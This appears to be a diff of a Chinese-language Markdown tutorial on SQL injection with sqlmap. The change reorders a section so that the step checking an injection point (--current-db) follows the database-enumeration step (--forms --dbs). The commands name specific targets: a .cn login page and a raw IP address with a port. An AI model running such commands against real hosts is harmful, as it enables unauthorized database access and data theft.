@@ -40,18 +40,19 @@ sqlmap -u http://vip.fj0730.cn/login.asp --forms
 
 比如数据库是：Microsoft SQL Server，也就是mssql；
 
-
-### 1 检测注入点是否可用
-```
-输入python sqlmap.py -u “[http://219.153.49.228:46548/new_list.php?id=1”](http://219.153.49.228:46548/new_list.php?id=1%E2%80%9D) --current-db
-这里引号内是需要注入的网址，“–current-db”则是获取数据库名
-```
-
 ### 2、查找数据库
 
 ```
 sqlmap -u http://vip.fj0730.cn/login.asp --forms --dbs
 ```
+
+### 检测注入点是否可用
+```
+输入python sqlmap.py -u “[http://219.153.49.228:46548/new_list.php?id=1”](http://219.153.49.228:46548/new_list.php?id=1%E2%80%9D) --current-db
+这里引号内是需要注入的网址，“–current-db”则是获取数据库名
+```
+
+
 
 
 * 由 chrome 中的 payload ，找出 post 的參數
